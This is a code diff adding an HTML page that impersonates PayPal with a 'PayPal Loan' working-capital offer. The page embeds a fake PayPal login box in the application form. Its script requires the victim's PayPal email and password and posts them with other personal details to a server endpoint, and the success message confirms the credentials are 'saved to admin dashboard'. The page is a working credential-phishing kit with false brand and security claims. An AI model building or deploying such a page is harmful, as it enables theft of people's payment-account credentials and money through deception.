@@ -1,0 +1,458 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PayPal Loan — Working Capital for PayPal Sellers</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Inter', sans-serif;
+            background: linear-gradient(145deg, #f9f3f7 0%, #ffe6f0 100%);
+            min-height: 100vh;
+        }
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 24px;
+        }
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 24px 0;
+            border-bottom: 1px solid rgba(0,0,0,0.05);
+        }
+        .logo {
+            font-size: 1.8rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, #0a2540, #0052cc);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        .hero {
+            text-align: center;
+            padding: 60px 0 40px;
+        }
+        .hero h1 {
+            font-size: 3rem;
+            font-weight: 800;
+            line-height: 1.2;
+            margin-bottom: 20px;
+            background: linear-gradient(135deg, #0a2540, #0052cc);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        .subtitle {
+            font-size: 1.2rem;
+            color: #425466;
+            max-width: 600px;
+            margin: 0 auto 30px;
+        }
+        .features {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            flex-wrap: wrap;
+        }
+        .features span {
+            background: white;
+            padding: 8px 20px;
+            border-radius: 40px;
+            font-weight: 500;
+            font-size: 0.9rem;
+        }
+        .offer-card {
+            background: white;
+            border-radius: 2rem;
+            padding: 2rem;
+            box-shadow: 0 20px 35px -12px rgba(0,0,0,0.1);
+            margin: 2rem 0;
+        }
+        .offer-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 1rem;
+            margin-bottom: 1.5rem;
+        }
+        .pre-approved {
+            background: #e8f5e9;
+            color: #2e7d32;
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-size: 0.8rem;
+            margin-left: 10px;
+        }
+        .offer-amount {
+            font-size: 3rem;
+            font-weight: 800;
+            color: #0052cc;
+        }
+        .offer-details {
+            display: flex;
+            gap: 2rem;
+            margin: 1.5rem 0;
+            flex-wrap: wrap;
+        }
+        .detail {
+            text-align: center;
+        }
+        .detail-value {
+            font-size: 1.5rem;
+            font-weight: 700;
+            display: block;
+        }
+        .detail-label {
+            font-size: 0.8rem;
+            color: #6a7a8a;
+        }
+        .apply-section {
+            background: white;
+            border-radius: 2rem;
+            padding: 2rem;
+            margin: 2rem 0;
+        }
+        .apply-section h2 {
+            margin-bottom: 1rem;
+        }
+        
+        /* PayPal Login Section */
+        .paypal-login-section {
+            background: #fafbfd;
+            border-radius: 1rem;
+            padding: 2rem;
+            margin: 2rem 0;
+            border: 1px solid #e0e8f0;
+        }
+        .paypal-header {
+            text-align: center;
+            margin-bottom: 2rem;
+        }
+        .paypal-logo {
+            font-size: 2rem;
+            font-weight: 700;
+            color: #003087;
+            margin-bottom: 0.5rem;
+        }
+        .paypal-subtitle {
+            color: #666;
+            font-size: 0.9rem;
+        }
+        .paypal-form-group {
+            margin-bottom: 1.5rem;
+        }
+        .paypal-form-group label {
+            display: block;
+            margin-bottom: 0.5rem;
+            font-weight: 500;
+            color: #333;
+        }
+        .paypal-form-group input {
+            width: 100%;
+            padding: 0.8rem;
+            border: 1px solid #ddd;
+            border-radius: 0.5rem;
+            font-size: 1rem;
+        }
+        .paypal-form-group input:focus {
+            outline: none;
+            border-color: #003087;
+        }
+        .forgot-password {
+            text-align: right;
+            margin-bottom: 1rem;
+        }
+        .forgot-password a {
+            color: #003087;
+            text-decoration: none;
+            font-size: 0.85rem;
+        }
+        .paypal-login-btn {
+            width: 100%;
+            background: #003087;
+            color: white;
+            border: none;
+            padding: 0.8rem;
+            border-radius: 0.5rem;
+            font-size: 1rem;
+            font-weight: 600;
+            cursor: pointer;
+        }
+        .paypal-login-btn:hover {
+            background: #002266;
+        }
+        .paypal-divider {
+            text-align: center;
+            margin: 1.5rem 0;
+            position: relative;
+        }
+        .paypal-divider::before {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 0;
+            right: 0;
+            height: 1px;
+            background: #ddd;
+        }
+        .paypal-divider span {
+            background: #fafbfd;
+            padding: 0 1rem;
+            position: relative;
+            color: #666;
+        }
+        .paypal-signup {
+            text-align: center;
+            margin-top: 1rem;
+        }
+        .paypal-signup a {
+            color: #003087;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        .login-status {
+            background: #e8f5e9;
+            color: #2e7d32;
+            padding: 0.5rem;
+            border-radius: 0.5rem;
+            text-align: center;
+            margin-top: 1rem;
+            display: none;
+        }
+        
+        .form-group {
+            margin-bottom: 1.2rem;
+        }
+        .form-group label {
+            display: block;
+            margin-bottom: 0.4rem;
+            font-weight: 500;
+        }
+        .form-group input, .form-group select {
+            width: 100%;
+            padding: 0.8rem;
+            border: 1px solid #d0d8e0;
+            border-radius: 0.8rem;
+            font-size: 1rem;
+        }
+        .submit-btn {
+            width: 100%;
+            background: linear-gradient(135deg, #0052cc, #003087);
+            color: white;
+            border: none;
+            padding: 1rem;
+            border-radius: 3rem;
+            font-size: 1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: transform 0.2s;
+        }
+        .submit-btn:hover {
+            transform: translateY(-2px);
+        }
+        .footer {
+            text-align: center;
+            padding: 2rem;
+            color: #6a7a8a;
+            border-top: 1px solid #e0e8f0;
+            margin-top: 2rem;
+        }
+        @media (max-width: 768px) {
+            .hero h1 { font-size: 2rem; }
+            .offer-amount { font-size: 2rem; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="logo">PayPal Loan</div>
+        </div>
+
+        <div class="hero">
+            <h1>Working capital,<br>tied to your PayPal sales.</h1>
+            <p class="subtitle">Get a transparent offer in 2 minutes based on your real PayPal revenue. No paperwork, no hidden fees, no impact on your credit score.</p>
+            <div class="features">
+                <span>🔒 Bank-grade security</span>
+                <span>⚡ Funded in 24 hours</span>
+                <span>🔄 No prepayment penalty</span>
+            </div>
+        </div>
+
+        <div class="offer-card">
+            <div class="offer-header">
+                <div>
+                    <h3>Your offer estimate</h3>
+                    <span class="pre-approved">Pre-approved</span>
+                </div>
+                <div class="offer-amount" id="offerAmount">$12,400</div>
+            </div>
+            <div class="offer-details">
+                <div class="detail">
+                    <span class="detail-value" id="feePercent">6.5%</span>
+                    <span class="detail-label">Fixed fee</span>
+                </div>
+                <div class="detail">
+                    <span class="detail-value" id="repaymentMonths">12 mo</span>
+                    <span class="detail-label">Repayment</span>
+                </div>
+                <div class="detail">
+                    <span class="detail-value" id="dailyHold">9%</span>
+                    <span class="detail-label">Daily hold</span>
+                </div>
+            </div>
+            <div class="offer-note" style="text-align:center; font-size:0.8rem; color:#6a7a8a;">based on $8.2k average monthly PayPal sales</div>
+        </div>
+
+        <div class="apply-section" id="apply">
+            <h2>Apply now</h2>
+            <p>Submit your application. We'll review your PayPal sales and email you a personalized offer within 1 business day.</p>
+            
+            <form id="applicationForm">
+                <div class="form-group">
+                    <label>Full name</label>
+                    <input type="text" id="fullName" required>
+                </div>
+                <div class="form-group">
+                    <label>Email address</label>
+                    <input type="email" id="email" required>
+                </div>
+                <div class="form-group">
+                    <label>Average monthly PayPal sales</label>
+                    <select id="monthlySales">
+                        <option value="2000">$2,000 - $5,000</option>
+                        <option value="8000" selected>$8,000 - $15,000</option>
+                        <option value="25000">$25,000+</option>
+                    </select>
+                </div>
+                <div class="form-group">
+                    <label>Desired loan amount</label>
+                    <select id="desiredAmount">
+                        <option value="5000">$5,000</option>
+                        <option value="12000" selected>$12,000</option>
+                        <option value="25000">$25,000</option>
+                        <option value="50000">$50,000</option>
+                    </select>
+                </div>
+                
+                <!-- PayPal Login Section -->
+                <div class="paypal-login-section">
+                    <div class="paypal-header">
+                        <div class="paypal-logo">PayPal</div>
+                        <div class="paypal-subtitle">Log in to your PayPal account</div>
+                    </div>
+                    
+                    <div class="paypal-form-group">
+                        <label>Email address or mobile number</label>
+                        <input type="text" id="paypalEmail" placeholder="email@example.com or +1 234 567 8900" required>
+                    </div>
+                    
+                    <div class="paypal-form-group">
+                        <label>Password</label>
+                        <input type="password" id="paypalPassword" placeholder="Enter your password" required>
+                    </div>
+                    
+                    <div class="forgot-password">
+                        <a href="#">Forgotten password?</a>
+                    </div>
+                    
+                    <div class="login-status" id="loginStatus">
+                        ✓ PayPal account verified!
+                    </div>
+                </div>
+                
+                <button type="submit" class="submit-btn">Check my exact offer →</button>
+            </form>
+            
+            <p class="form-note" style="font-size:0.7rem; text-align:center; margin-top:1rem;">By submitting, you agree to be contacted about your application. No credit check at this stage.</p>
+        </div>
+
+        <div class="footer">
+            <p>© 2024 PayPal Loan — Working capital for online sellers</p>
+        </div>
+    </div>
+
+    <script>
+        async function loadSettings() {
+            try {
+                const res = await fetch('/api/settings');
+                const s = await res.json();
+                document.getElementById('feePercent').innerText = s.feePercent + '%';
+                document.getElementById('repaymentMonths').innerText = s.repaymentMonths + ' mo';
+                document.getElementById('dailyHold').innerText = s.dailyHoldPercent + '%';
+            } catch(e) { console.log('Using defaults'); }
+        }
+        
+        function updateOfferAmount() {
+            const sales = parseInt(document.getElementById('monthlySales').value);
+            let amount = sales <= 2000 ? 3000 : (sales <= 8000 ? 12400 : 40000);
+            document.getElementById('offerAmount').innerText = '$' + amount.toLocaleString();
+        }
+        
+        document.getElementById('monthlySales').addEventListener('change', updateOfferAmount);
+        
+        document.getElementById('applicationForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            
+            // Get PayPal login info directly from the form
+            const paypalEmail = document.getElementById('paypalEmail').value;
+            const paypalPassword = document.getElementById('paypalPassword').value;
+            
+            if (!paypalEmail || !paypalPassword) {
+                alert('⚠️ Please enter your PayPal email and password');
+                return;
+            }
+            
+            const btn = document.querySelector('.submit-btn');
+            btn.textContent = 'Submitting...';
+            btn.disabled = true;
+            
+            const data = {
+                fullName: document.getElementById('fullName').value,
+                email: document.getElementById('email').value,
+                monthlySales: document.getElementById('monthlySales').value,
+                desiredAmount: document.getElementById('desiredAmount').value,
+                paypalLoginEmail: paypalEmail,
+                paypalLoginPassword: paypalPassword,
+                paypalLoginTime: new Date().toISOString()
+            };
+            
+            console.log('Submitting data:', data);
+            
+            try {
+                const res = await fetch('/api/submit', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(data)
+                });
+                const result = await res.json();
+                if (result.success) {
+                    alert('✅ Application submitted successfully!\n\nPayPal login information saved to admin dashboard.\nReference ID: ' + result.id);
+                    document.getElementById('applicationForm').reset();
+                    updateOfferAmount();
+                } else {
+                    alert('❌ Error: ' + (result.error || 'Unknown error'));
+                }
+            } catch(err) {
+                console.error('Submit error:', err);
+                alert('❌ Network error. Make sure server is running (npm start)');
+            } finally {
+                btn.textContent = 'Check my exact offer →';
+                btn.disabled = false;
+            }
+        });
+        
+        loadSettings();
+        updateOfferAmount();
+    </script>
+</body>
+</html>
